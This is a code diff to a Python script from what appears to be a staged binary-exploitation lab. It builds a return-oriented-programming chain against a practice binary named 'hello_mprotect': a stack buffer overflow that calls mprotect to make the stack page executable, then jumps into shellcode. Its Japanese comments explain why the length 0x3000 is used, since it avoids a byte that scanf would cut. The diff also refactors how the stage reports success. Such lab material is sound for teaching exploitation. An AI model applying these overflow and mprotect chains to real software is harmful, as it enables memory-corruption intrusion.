@@ -23,6 +23,10 @@ from . import marker as stage_marker
 
 BIN = "hello_mprotect"
 # OFFSET = 264 は common.OFFSET を共有（buf[256] + 保存 rbp[8]）
+# x86_64 のページは 4KB (0x1000) だが、2 ページ分の 0x2000 は LE 第 2 バイトが 0x20（空白）で
+# scanf("%s") に切られるため、空白を含まない 3 ページ分 (0x3000) を指定する（T163）。
+MPROTECT_SCANF_SAFE_LEN = 0x3000
+PROT_RWX = 7
 
 
 def shellcodes():
@@ -66,11 +70,11 @@ def attempt(sc):
     libc.address = base
 
     chain = flat_arch(
-        p64(c["gadget_stack_page"]),          # rdi = rsp & ~0xfff
-        p64(c["gadget_pop_rsi"]), p64(0x3000),   # 0x2000 は 2 バイト目が空白なので避ける
-        p64(c["gadget_pop_rdx"]), p64(7),     # PROT_READ|WRITE|EXEC
+        p64(c["gadget_stack_page"]),                      # rdi = rsp & ~0xfff
+        p64(c["gadget_pop_rsi"]), p64(MPROTECT_SCANF_SAFE_LEN),
+        p64(c["gadget_pop_rdx"]), p64(PROT_RWX),
         p64(libc.symbols["mprotect"]),
-        p64(c["gadget_jmp_rsp"]),             # ← この先のシェルコードへ
+        p64(c["gadget_jmp_rsp"]),                         # ← この先のシェルコードへ
         sc,
     )
     payload = flat_arch(b"A" * OFFSET, chain)
@@ -126,19 +130,5 @@ def main():
 
 
 def run() -> bool:
-    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
-
-    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
-    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
-    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
-    """
-    try:
-        rc = main()
-    except SystemExit as e:
-        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
-    if rc is None:            # 判定を返していない main は失敗扱い（以前は成功にしていた）
-        log.failure("main() が成否を返していない（run() が判定できない）")
-        return False
-    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
-        return rc
-    return rc == 0            # 0/1 を返す段階
+    """段階を実行して成否を返す（T338）。"""
+    return run_main(main)
